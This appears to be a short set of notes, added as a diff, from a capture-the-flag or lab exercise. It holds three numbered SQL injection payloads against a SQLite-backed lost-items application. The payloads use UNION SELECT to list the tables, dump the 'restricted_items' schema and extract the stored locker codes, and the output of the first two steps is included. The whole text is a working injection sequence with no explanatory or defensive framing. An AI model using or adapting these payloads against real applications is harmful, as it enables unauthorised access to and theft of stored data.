@@ -1,0 +1,12 @@
+1)
+rossi')) union select 1,group_concat(tbl_name),3,4,5,6,7,8 from sqlite_master where type='table' -- -
+
+flights,sqlite_sequence,lost_items,restricted_items,contact_requests
+
+2) 
+rossi')) union select 1,sql,3,4,5,6,7,8 from sqlite_master where type='table' and tbl_name='restricted_items' -- -
+
+CREATE TABLE restricted_items ( id INTEGER PRIMARY KEY AUTOINCREMENT, item_description TEXT NOT NULL, locker_code TEXT NOT NULL )
+
+3)
+rossi')) union select 1,id,item_description,locker_code,5,6,7,8 from restricted_items -- -
